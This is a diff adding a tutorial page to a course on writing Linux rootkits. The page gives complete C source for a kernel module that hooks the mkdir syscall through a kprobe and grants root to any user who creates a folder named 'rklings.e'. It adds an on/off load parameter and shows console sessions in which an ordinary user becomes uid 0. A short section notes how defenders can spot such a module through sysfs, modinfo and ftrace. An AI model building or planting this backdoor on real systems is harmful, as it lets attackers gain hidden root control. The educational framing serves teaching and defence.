@@ -1,0 +1,155 @@
+---
+title: Remembering a setting
+description: Give a module a value when you load it, so you can turn the rootkit on and off.
+---
+
+import Call from '../../../../components/Call.astro';
+import Next from '../../../../components/Next.astro';
+import Opener from '../../../../components/Opener.astro';
+
+Our module will have one setting, named `active`, which says whether the rootkit should do its work or stay quiet. Its work is the hook from [Giving yourself root](/foundations/first-kernel-module/giving-yourself-root/): when a program creates a folder named `rklings.e`, the handler makes the caller's shell root. You'll load the module once active, where it hands out root, and once with the setting off, where it does nothing.
+
+<Opener of="remembering-a-setting" />
+
+## Writing the module
+
+Open `rklings.c` from the last chapter. The probe, the handler, and `creds.h` next to it are the root-giver's. Add the two lines that declare the setting, one word to the handler that decides whether to escalate, and two messages that report the setting when the module loads and when it leaves. The description changes too. The marked lines are the change:
+
+```c title="rklings.c" {8-9,18,30,37,44}
+#include <linux/module.h>
+#include <linux/kprobes.h>
+#include <linux/sched.h>
+#include <linux/uaccess.h>
+#include <asm/ptrace.h>
+#include "creds.h"
+
+static bool active = true;
+module_param(active, bool, 0);
+
+static int on_mkdir(struct kprobe *probe, struct pt_regs *regs)
+{
+	struct pt_regs *args = (struct pt_regs *)regs_get_kernel_argument(regs, 0);
+	char name[128];
+
+	if (strncpy_from_user(name, (const char __user *)args->di, sizeof(name)) <= 0)
+		return 0;
+	if (active && strcmp(name, "rklings.e") == 0)
+		rk_escalate_pid(task_ppid_nr(current));
+	return 0;
+}
+
+static struct kprobe probe = {
+	.symbol_name = "__x64_sys_mkdir",
+	.pre_handler = on_mkdir,
+};
+
+static int rk_init(void)
+{
+	pr_info("rklings: loaded, active=%d\n", active);
+	return register_kprobe(&probe);
+}
+
+static void rk_exit(void)
+{
+	unregister_kprobe(&probe);
+	pr_info("rklings: unloaded, active=%d\n", active);
+}
+
+module_init(rk_init);
+module_exit(rk_exit);
+
+MODULE_LICENSE("GPL");
+MODULE_DESCRIPTION("Gives root on rklings.e when active");
+```
+
+`active` is an ordinary variable. The line below it lets us choose its value from the outside:
+
+<Call
+	kind="Kernel macro"
+	name="module_param"
+	does="Turns a variable into a parameter, which can be set when the module is loaded."
+	header="linux/module.h"
+	code={'module_param(`active`, `bool`, `0`);'}
+	args={[
+		{ name: 'variable', text: 'The parameter gets the same name.' },
+		{ name: 'type', text: 'A `bool` is either true or false.' },
+		{ name: 'permissions', text: "Who can read the parameter in a file while the module is loaded. 0 means that there is no such file, and we'll change this below." },
+	]}
+/>
+
+The handler now checks `active` before it matches the name. If the setting is false, the handler returns without escalating, and the kernel creates the folder as usual.
+
+## Choosing a value
+
+Build the module and load it. It keeps the default, so `active` is true. Become `alice`, the ordinary user from the last chapter, and create the trigger folder:
+
+```console
+# cd /root/code/rklings
+# make
+# insmod ./rklings.ko
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ rmdir rklings.e
+alice$ exit
+```
+
+`alice` is root, the same as in the last chapter. We didn't choose anything, so the setting has the value from the code.
+
+Now remove the module, and load it again with the setting off:
+
+```console
+# rmmod rklings
+# insmod ./rklings.ko active=0
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=1001(alice) gid=1001(alice) groups=1001(alice)
+alice$ rmdir rklings.e
+alice$ exit
+```
+
+This time `active` is false, so `alice` stays `alice`.
+
+## Where the value lives
+
+The kernel loads the variable together with the module's code, and it stays there until the module is removed. That is why the handler can read it each time a program creates a folder, and why `active=0` holds until you unload and reload the module.
+
+## Who else can see it?
+
+The last argument of `module_param` decides whether the kernel shows the setting in a file. Change it to `0444`, which lets everyone read it:
+
+```c title="rklings.c" del={1} ins={2}
+module_param(active, bool, 0);
+module_param(active, bool, 0444);
+```
+
+Remove the module that is still loaded with `rmmod rklings`. Then build the new one, load it, and look into its folder:
+
+```console
+# make
+# insmod ./rklings.ko active=0
+# cat /sys/module/rklings/parameters/active
+N
+```
+
+Any user can now read the settings of the rootkit, and the names of the settings alone say a lot. With 0, the file doesn't exist.
+
+For an unknown module, this folder is one of the first places to look, because the author may have forgotten it. `modinfo` also lists the settings, from the module's file.
+
+Even with `active=0`, a defender can still find the rootkit. Its probe stays registered, so the function it hooked is still named in ftrace, where [Catching it](/foundations/first-kernel-module/what-it-leaves-behind/) looked for it.
+
+Change the line back to 0, run `make`, and remove the module.
+
+## Further reading
+
+- Kaiwan N. Billimoria, *Linux Kernel Programming*, 2nd edition, chapter 5, explains module parameters.
+
+<Next question="Where do we store something that arrives later?" href="/foundations/state-and-ownership/asking-for-memory/" page="3.2 Asking for memory">
+
+We knew about `active` when we wrote the module, so we could give it a variable. But nobody knows in advance how many files a rootkit will have to hide.
+
+</Next>
